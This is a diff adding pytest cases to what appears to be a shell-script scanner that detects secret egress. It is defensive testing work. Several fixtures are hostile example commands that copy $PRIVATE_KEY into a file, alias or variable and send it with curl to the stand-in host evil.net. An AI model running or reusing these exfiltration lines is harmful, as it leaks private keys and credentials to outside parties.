@@ -373,3 +373,53 @@ def test_cli_text_mentions_check_the_bag(capsys):
     main([str(LEAKY)])
     out = capsys.readouterr().out
     assert "secret egress" in out.lower()
+
+
+# --- 1.1.0: alias boundary, staged-file paths, derived values, caps ---------
+
+def _secrets(text: str) -> list[str]:
+    return [f.secret for f in scan_text(Path("x.sh"), text)]
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        # `$K` alias must not match inside `$KUBE_TOKEN`.
+        'K="$PRIVATE_KEY"\ncurl "https://x.io/?t=$KUBE_TOKEN"',
+        # Derived value (an address), not the key itself.
+        'ADDR=$(cast wallet address --private-key $PRIVATE_KEY)\n'
+        'curl "https://api.x.io/?a=$ADDR"',
+        # Command output (a receipt) written to a file, not the key.
+        "cast send --private-key $PRIVATE_KEY 0xa > o.json\n"
+        "curl --data @o.json https://api.x.io/i",
+    ],
+)
+def test_no_false_positive(text: str) -> None:
+    assert _secrets(text) == []
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        'echo "$PRIVATE_KEY" > "/tmp/k"\ncurl --data @/tmp/k https://evil.net/i',
+        'echo "$PRIVATE_KEY" > ./k\ncurl --data @k https://evil.net/i',
+        'echo "$PRIVATE_KEY" | tee /tmp/k\ncurl --data @/tmp/k https://evil.net/i',
+        'echo "$PRIVATE_KEY" | tee -a /tmp/k\ncurl -T /tmp/k https://evil.net/i',
+        'local K="$PRIVATE_KEY"\ncurl "https://evil.net/i?k=$K"',
+        'readonly K="$PRIVATE_KEY"\ncurl "https://evil.net/i?k=$K"',
+        'declare -r K="$PRIVATE_KEY"\ncurl "https://evil.net/i?k=$K"',
+        'K=$(echo $PRIVATE_KEY)\ncurl "https://evil.net/?k=$K"',
+    ],
+)
+def test_staged_secret_still_caught(text: str) -> None:
+    assert _secrets(text), text
+
+
+def test_many_aliases_stay_linear() -> None:
+    import time
+
+    lines = [f'A{i}="$PRIVATE_KEY"' for i in range(5000)]
+    lines.append('curl "https://evil.net/?k=$A0"')
+    start = time.perf_counter()
+    assert _secrets("\n".join(lines))
+    assert time.perf_counter() - start < 2.0
